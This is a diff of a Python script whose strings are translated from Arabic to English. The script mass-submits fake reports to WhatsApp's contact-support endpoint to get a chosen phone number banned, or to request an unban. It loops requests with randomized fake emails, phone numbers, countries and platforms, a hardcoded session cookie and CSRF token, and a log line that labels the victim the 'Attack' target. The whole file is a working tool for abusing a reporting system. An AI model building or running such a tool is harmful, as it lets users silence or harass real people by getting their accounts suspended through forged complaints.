@@ -7,54 +7,51 @@ import string
 from colorama import Fore, Style, init
 init(autoreset=True)
 import os
-print(f"تم الإنشاء بواسطة 🅘🅜🅜🅤 🚩 2026/04/13 بواسطة الأسطورة طه")
+
+print(f"Created by The Legend Taha 🚩 2026/4/13")
 
 def is_valid_country_code(phone_number):
-    pattern = r"^\+\d{1,4}\d{10,12}$"  # تم التعديل للسماح بـ 10 إلى 12 رقماً
+    pattern = r"^\+\d{1,4}\d{10,12}$"
     return re.match(pattern, phone_number) is not None
 
 while True:
-    user_input = input(Fore.CYAN + "أدخل رقم الهاتف مع رمز الدولة (مثال: +92123456789): ")
+    user_input = input(Fore.CYAN + "Enter the phone number with country code (e.g. +967776529019): ")
     
-    # التحقق باستخدام التعبير المنتظم
     if is_valid_country_code(user_input):
         replacement_number = user_input
-        print(f"الرقم المدخل صالح: {replacement_number}")
+        print(f"The entered number is valid: {replacement_number}")
 
-        # خيار لاختيار حظر أو إلغاء حظر
-        choice = input("هل تريد؟ (ban/unban): ").strip().lower()
+        choice = input("Do you want to?? (ban/unban): ").strip().lower()
         
         if choice == "ban":
             with open('message_ban_whatsapp.json', 'r', encoding='utf-8') as file:
                 ban = json.load(file)
-            print("تم تأكيد الرقم بنجاح.")
+            print("The number has been confirmed successfully.")
             break
         elif choice == "unban":
             with open('message_unban_whatsapp.json', 'r', encoding='utf-8') as file:
                 ban = json.load(file)
-            print("تم تأكيد الرقم بنجاح.")
+            print("The number has been confirmed successfully.")
             break
         else:
-            print("خيار غير صالح، الرجاء اختيار 'ban' أو 'unban'.")
+            print("Invalid choice, please choose 'ban' or 'unban'.")
     else:
-        print(f"{Fore.RED}الرجاء إدخال رقم صالح مع رمز الدولة، مثل: +20123456789")
+        print(f"{Fore.RED}Please enter a valid number with a country code, like: +967776529019")
 
 def get_request_count():
     while True:
         try:
-            num_requests = int(input(Fore.CYAN + "أدخل عدد الطلبات المراد إرسالها: "))
+            num_requests = int(input(Fore.CYAN + "Enter the number of requests to send: "))
             if num_requests > 0:
                 return num_requests
             else:
-                print(Fore.RED + "الرجاء إدخال رقم أكبر من 0.")
+                print(Fore.RED + "Please enter a number greater than 0.")
         except ValueError:
-            print(Fore.RED + "الرجاء إدخال رقم صالح.")
+            print(Fore.RED + "Please enter a valid number.")
 
 num_requests = get_request_count()        
-# الرابط المستهدف
 url = "https://www.whatsapp.com/contact/noclient/async/new/"
 
-# رؤوس الطلب
 headers = {
     "Host": "www.whatsapp.com",
     "Cookie": "wa_lang_pref=ar; wa_ul=f01bc326-4a06-4e08-82d9-00b74ae8e830; wa_csrf=HVi-YVV_BloLmh-WHL8Ufz",
@@ -75,7 +72,6 @@ headers = {
     "Accept-Encoding": "gzip, deflate, br"
 }
 
-# قالب البيانات المرسلة في الطلب
 data = {
     "country_selector": "",
     "email": "", 
@@ -100,7 +96,7 @@ data = {
 }
 
 def generate_random_email():
-    length = 10  # طول الجزء العشوائي من الاسم
+    length = 10
     random_name = ''.join(random.choices(string.ascii_lowercase + string.digits, k=length))
     return f"{random_name}@gmail.com"
 
@@ -127,17 +123,15 @@ def send_requests(num_requests, delay):
     with open("ips.db", "r") as file:
         ip = file.readlines()
 
-    countries = ["EG", "US", "KR", "CN", "IN"]  # قائمة الدول للاختيار منها
+    countries = ["EG", "US", "KR", "CN", "IN"]
     for item in ban:
         item['message'] = item['message'].replace("[###]", replacement_number)
 
     for i in range(num_requests):
         try:
-            # اختيار سطر عشوائي من القائمة
             random_name_phones = random.choice(phone).strip()
             random_ip = random.choice(ip).strip()
             random_item = random.choice(ban)
-            # اختيار دولة عشوائية من القائمة
             country_selector = random.choice(countries)
             platforms = ["ANDROID", "IPHONE", "WHATS_APP_WEB_DESKTOP", "KAIOS", "OTHER"]
             jazoest = f"20000{random.randint(10000, 99999)}"
@@ -147,8 +141,8 @@ def send_requests(num_requests, delay):
             __rev = random.randint(1000000000, 9999999999)
             data["country_selector"] = country_selector
             data["email"] = generate_random_email()
-            data["email_confirm"] = data["email"]  # التأكد من أن email_confirm مطابق لـ email
-            data["phone_number"] = generate_random_phone(country_selector)  # إنشاء رقم هاتف بناءً على الدولة
+            data["email_confirm"] = data["email"]
+            data["phone_number"] = generate_random_phone(country_selector)
             data["your_message"] = random_item['subject'] + "%A0" + random_item['message']
             data["platform"] = random.choice(platforms)
             data["jazoest"] = jazoest
@@ -158,15 +152,13 @@ def send_requests(num_requests, delay):
             data["__rev"] = __rev
             response = requests.post(url, headers=headers, data=data)
 
-            # التحقق مما إذا كان الطلب ناجحاً (رمز الحالة 200)
             if response.status_code == 200:
-                print(f"{Fore.RED}طلب:{Fore.GREEN}({i+1}) {Fore.RED}الجهاز?:{Fore.GREEN}{random_name_phones} {Fore.RED}IP:{Fore.GREEN}{random_ip} {Fore.BLUE}-> {Fore.WHITE}البريد:{data['email']} | الهاتف:{country_selector} {data['phone_number']} | الهجوم -> {replacement_number}")
+                print(f"{Fore.RED}Request:{Fore.GREEN}({i+1}) {Fore.RED}Device?:{Fore.GREEN}{random_name_phones} {Fore.RED}IP:{Fore.GREEN}{random_ip} {Fore.BLUE}-> {Fore.WHITE}Email:{data['email']} | Phone:{country_selector} {data['phone_number']} | Attack -> {replacement_number}")
                 save_response_to_log(response.text) 
             else:
-                print(Fore.RED + f"{random_ip} {i+1} - فشل الطلب برمز الحالة: {response.status_code}")
+                print(Fore.RED + f"{random_ip} {i+1} - Request failed with status code: {response.status_code}")
             time.sleep(delay)
         except requests.exceptions.RequestException as e:
-            print(f"{random_name_phones} {i+1} - حدث خطأ: {e}")
+            print(f"{random_name_phones} {i+1} - An error occurred: {e}")
 
-# إرسال 5 طلبات مع تأخير 10 ثوانٍ بين كل طلب
 send_requests(num_requests, 10)
